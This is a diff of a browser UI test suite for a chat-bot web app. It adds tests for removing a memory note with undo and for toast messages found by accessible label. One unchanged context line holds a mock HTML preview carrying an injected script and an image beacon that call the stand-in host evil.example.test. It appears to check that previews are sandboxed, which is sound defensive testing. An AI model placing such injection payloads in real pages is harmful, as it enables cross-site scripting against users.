@@ -902,6 +902,13 @@ try {
                     body: '<!DOCTYPE html><html><body><h1 id="preview-heading">Quarterly report</h1><script>window.__ran = true; parent.document.title = "pwned"; fetch("https://evil.example.test/script");</script><img src="https://evil.example.test/beacon.png" onerror="window.__ran = true"></body></html>',
                 });
             });
+            const sampleNote = {
+                id: '0196f1a0-0000-7000-8000-0000000000ac',
+                text: 'Sample review starts on Monday.',
+                writtenBy: 'person',
+                changedAt: thread.lastActivityAt,
+            };
+            let memoryNotePresent = true;
             let sideChatDeleted = false;
             let sideChatReads = 0;
             let finishSideChatRead;
@@ -1119,6 +1126,17 @@ try {
                     body = current === 'bot-editor-limits'
                         ? { maxSteps: null, maxTokens: 5000000, maxDelegations: 2147483647, canRemoveUsageLimit: true }
                         : { maxSteps: 20, maxTokens: 10000, maxDelegations: 3 };
+                }
+                else if (current === 'memory-action-toast' && address.endsWith(`/bots/${botId}/memory`)) {
+                    body = { enabled: true, nearlyFull: false, notes: memoryNotePresent ? [sampleNote] : [] };
+                }
+                else if (current === 'memory-action-toast' && address.endsWith(`/memory/notes/${sampleNote.id}`) && method === 'DELETE') {
+                    memoryNotePresent = false;
+                    body = { id: sampleNote.id, undo: 'sample undo receipt', undoUntil: new Date(Date.now() + 60000).toISOString() };
+                }
+                else if (current === 'memory-action-toast' && address.endsWith('/memory/notes/restore') && method === 'POST') {
+                    memoryNotePresent = true;
+                    body = sampleNote;
                 }
                 else if (address.endsWith(`/bots/${botId}/side-chats`)) {
                     if (current === 'side-chat-actions' && ++sideChatReads === 1) {
@@ -2627,7 +2645,7 @@ try {
             await page.waitForURL(`${origin}/talk/${botId}/side`);
             assert.equal(sideChatDeleted, true, 'Confirming the deletion removes the side chat.');
             await deleteRow.waitFor({ state: 'hidden' });
-            const deletedNotice = page.getByText('Deleted Sample side chat.', { exact: false }).first();
+            const deletedNotice = page.getByLabel('Success Deleted Sample side chat.', { exact: true });
             await deletedNotice.waitFor({ state: 'visible' });
             await captureSideChats('side-chats-empty');
             progress(`side chat actions ${width} ${theme}`);
@@ -2642,6 +2660,25 @@ try {
             finishOlderSideChatRead();
             await page.getByRole('link', { name: /Sample older side chat/ }).waitFor({ state: 'visible' });
             progress(`side chat pages ${width} ${theme}`);
+
+            current = 'memory-action-toast';
+            await loadLinks('/memory');
+            const removeNote = page.getByRole('button', { name: `Remove the note: ${sampleNote.text}`, exact: true });
+            await removeNote.waitFor({ state: 'visible' });
+            await removeNote.dispatchEvent('click');
+            const undoNote = page.getByRole('button', { name: `Undo removing the note: ${sampleNote.text}`, exact: true });
+            await undoNote.waitFor({ state: 'visible' });
+            const memoryHeading = page.getByRole('heading', { name: 'Memory', exact: true });
+            await memoryHeading.waitFor({ state: 'visible' });
+            await focusSettled(page);
+            const [undoBounds, memoryBounds] = await Promise.all([undoNote.boundingBox(), memoryHeading.boundingBox()]);
+            assert.ok(undoBounds && memoryBounds && undoBounds.y + undoBounds.height <= memoryBounds.y,
+                'Undo has its own space above the screen.');
+            await captureSideChats('toast-undo');
+            await undoNote.dispatchEvent('click');
+            await removeNote.waitFor({ state: 'visible' });
+            await undoNote.waitFor({ state: 'detached' });
+            progress(`toast action ${width} ${theme}`);
 
             current = 'conversation-status';
             await loadLinks();
@@ -2942,7 +2979,7 @@ async function checkComposerBounds(page, width) {
 async function checkPastedAndDroppedFiles(page, uploadedFiles, width, theme) {
     const field = page.getByRole('textbox', { name: 'Message to Sample bot', exact: true });
     const dropLine = page.getByText('Drop the files to attach them.', { exact: true });
-    const pasteFailed = page.getByText('What was pasted could not be attached.');
+    const pasteFailed = page.getByLabel('Error What was pasted could not be attached.', { exact: true });
     // A complete PNG (signature, header, pixels, end), so what is uploaded can be checked byte for byte.
     const png = [...Buffer.from(samplePng, 'base64')];
     // A file copied from storage carries the time it was last changed; a picture the browser made for the paste, now.
@@ -3053,16 +3090,16 @@ async function checkPastedAndDroppedFiles(page, uploadedFiles, width, theme) {
         { name: 'first.png', bytes: png, lastModified: longAgo },
         { name: 'second.png', bytes: png, lastModified: longAgo },
     ]), true);
-    await pasteFailed.first().waitFor({ state: 'visible', timeout: 10000 });
+    await pasteFailed.waitFor({ state: 'visible', timeout: 10000 });
     await page.evaluate(() => globalThis.droverCheckRead());
     assert.equal(await held(), 0, 'A paste that failed holds no bytes.');
-    const [toastBounds, fieldBounds] = await Promise.all([pasteFailed.first().boundingBox(), field.boundingBox()]);
+    const [toastBounds, fieldBounds] = await Promise.all([pasteFailed.boundingBox(), field.boundingBox()]);
     assert.ok(toastBounds && fieldBounds && toastBounds.y < 100 && toastBounds.y + toastBounds.height < fieldBounds.y,
         'The error appears at the top, clear of the composer.');
     assert.equal(await field.evaluate(node => document.activeElement === node), true, 'The error leaves focus in the composer.');
     assert.equal(await page.getByRole('button', { name: /^Dismiss:/ }).count(), 0, 'Routine errors need no dismissal.');
     await page.screenshot({ path: path.join(pictures, `toast-error-${width}-${theme}.png`) });
-    await pasteFailed.first().waitFor({ state: 'detached', timeout: 8000 });
+    await pasteFailed.waitFor({ state: 'detached', timeout: 8000 });
     assert.equal(uploadedFiles.length, 2, 'Nothing of a paste that failed is uploaded.');
 
     // The drop line goes away after a drop and after a drag leaves the conversation.
@@ -3175,7 +3212,8 @@ async function checkPastedAndDroppedFiles(page, uploadedFiles, width, theme) {
     assert.equal(await paste(Array.from({ length: 150 }, (_, index) => ({
         name: `many ${index + 1}.png`, bytes: png, lastModified: longAgo,
     }))), true);
-    await page.getByText('Only the first 100 files were taken.').first().waitFor({ state: 'attached', timeout: 10000 });
+    const uploadWarning = page.getByLabel('Warning Only the first 100 files were taken.', { exact: true });
+    await uploadWarning.waitFor({ state: 'attached', timeout: 10000 });
     const remove = page.getByRole('button', { name: /^Remove / });
     await remove.nth(102).waitFor({ state: 'attached', timeout: 10000 });
     assert.equal(await remove.count(), 103, 'The hundred files taken stand beside the three attached before.');
@@ -3183,7 +3221,7 @@ async function checkPastedAndDroppedFiles(page, uploadedFiles, width, theme) {
     while (await remove.count() > 0) {
         await remove.first().dispatchEvent('click');
     }
-    await page.getByText('Only the first 100 files were taken.').first().waitFor({ state: 'detached', timeout: 8000 });
+    await uploadWarning.waitFor({ state: 'detached', timeout: 8000 });
 
     // The paste belongs to the field it was made in: the cursor leaves while the file is read, and it still arrives.
     // It comes last, since the cursor is not brought back to the field after it.
